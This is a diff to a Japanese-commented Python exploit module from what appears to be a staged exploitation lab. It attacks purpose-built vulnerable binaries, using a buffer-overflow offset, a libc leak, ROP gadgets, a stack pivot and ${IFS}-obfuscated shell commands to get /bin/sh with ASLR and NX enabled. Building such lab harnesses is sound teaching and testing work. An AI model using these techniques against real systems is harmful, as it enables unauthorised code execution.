@@ -1,5 +1,7 @@
 """exploit_aslr.py の段階。"""
 from .common import *  # noqa: F401,F403
+
+from . import marker as stage_marker
 # -*- coding: utf-8 -*-
 """
 ASLR を有効(/proc/sys/kernel/randomize_va_space = 2)にしたままの攻略 PoC。
@@ -33,7 +35,7 @@ hello は「情報リークの口が無い」「引数設定ガジェットが�
 
 
 OFFSET = 264
-CMD = "id;hostname;echo${IFS}PWNED_WITH_ASLR_ON"   # 突破口 A 用(空白は ${IFS} で回避)
+CMD = f"id;hostname;echo${{IFS}}{stage_marker(2)}"   # 突破口 A 用(空白は ${IFS} で回避)
 WHITESPACE = b"\t\n\x0b\x0c\r "                     # scanf(%s) を止めるバイト
 # canonical PTY 経由で送る 1 段目で避けるべきバイト(空白 + VEOF=0x04)
 PTY_BAD = WHITESPACE + b"\x04"
@@ -59,8 +61,8 @@ def pop_shell():
     body = out.split(b"\n", 1)[-1].decode(errors="replace").strip()
     # 成否を返す。以前は何も返さず、呼び出し側が None を「成功」と扱っていたため、
     # シェルが取れていなくても PASS し得た（レビューで発見）。
-    if "PWNED_WITH_ASLR_ON" not in out.decode(errors="replace"):
-        log.failure("期待した出力（PWNED_WITH_ASLR_ON）が出ていない")
+    if stage_marker(2) not in out.decode(errors="replace"):
+        log.failure(f"期待した出力（{stage_marker(2)}）が出ていない")
         return False
     log.success("ASLR 有効のまま起動した /bin/sh の出力:\n%s", body)
     return True
@@ -137,7 +139,9 @@ def leak_libc():
 # ====================================================================
 def pop_shell_nx(retries=12):
     elf = ELF(binary("hello_vuln_nx"), checksec=False)
-    libc = elf.libc
+    # elf.libc はホストの ldd に頼るので、クロスビルドしたバイナリでは解決できない
+    # （"Cannot execute ... to get /proc/self/maps"）。ゲストの libc を直接開く。
+    libc = ELF(LIBC_PATH, checksec=False)
     g = lambda n: elf.sym[n]
 
     # 空白を含まない .bss アドレスを選ぶ(canonical PTY で送る 1 段目用)
@@ -156,13 +160,15 @@ def pop_shell_nx(retries=12):
         g("gadget_pop_rsp"), bss,                                       # pivot → 2 段目実行
     )
     if any(b in PTY_BAD for b in stage1):
-        log.error("stage1 に PTY で使えないバイトが含まれます")
-        return
+        log.failure("stage1 に PTY で使えないバイトが含まれます")
+        return False
 
     for attempt in range(retries):
         mfd, sfd = pty.openpty()
         _set_canonical(sfd)
-        p = subprocess.Popen(["./hello_vuln_nx"], stdin=sfd, stdout=sfd, stderr=sfd,
+        # バイナリは x64/ にあるので common.binary() で解決する（以前は "./hello_vuln_nx"
+        # を直接叩いていて、この経路が一度も走っていなかったため気づかなかった）
+        p = subprocess.Popen(argv("hello_vuln_nx"), stdin=sfd, stdout=sfd, stderr=sfd,
                              close_fds=True)
 
         os.write(mfd, stage1 + b"\n")
@@ -185,17 +191,18 @@ def pop_shell_nx(retries=12):
         tty.setraw(sfd)                              # 2 段目は raw で生バイトを read させる
         os.write(mfd, stage2)
         time.sleep(0.3)
-        os.write(mfd, b"id; hostname; echo PWNED_NX_AND_ASLR\n")
+        os.write(mfd, f"id; hostname; echo {stage_marker(3)}\n".encode())
         time.sleep(0.5)
         out = read_for(mfd, t=0.8)
         p.kill(); os.close(mfd); os.close(sfd)
 
-        if b"PWNED_NX_AND_ASLR" in out or b"uid=" in out:
+        if stage_marker(3).encode() in out or b"uid=" in out:
             log.success("libc base = %#x", base)
             log.success("NX+ASLR 両有効のまま取得した /bin/sh の出力(try %d):\n%s",
                         attempt, out.decode(errors="replace").strip())
-            return
-    log.error("%d 回試行しましたが失敗しました", retries)
+            return True
+    log.failure("%d 回試行しましたが失敗しました", retries)
+    return False
 
 
 def main():
@@ -220,12 +227,8 @@ def run() -> bool:
     何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
     3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
     """
-    try:
-        rc = main()
-    except SystemExit as e:
-        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
-    if rc is None:            # print だけで終わる段階は成功扱い
-        return True
-    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
-        return rc
-    return rc == 0            # 0/1 を返す段階
+    # このモジュールは Lv2（ASLR 単独）の段階。Lv3（NX も有効）は lv03_nx.py が
+    # pop_shell_nx() を呼ぶ。以前は run() が main() を parse_args([]) で呼んでいたため
+    # --nx が常に False になり、Lv3 が Lv2 の経路を走っていた（NX を実演していない
+    # 偽陽性。Lv3 の判定を台帳の marker に締めたときに発覚した）。
+    return bool(pop_shell())
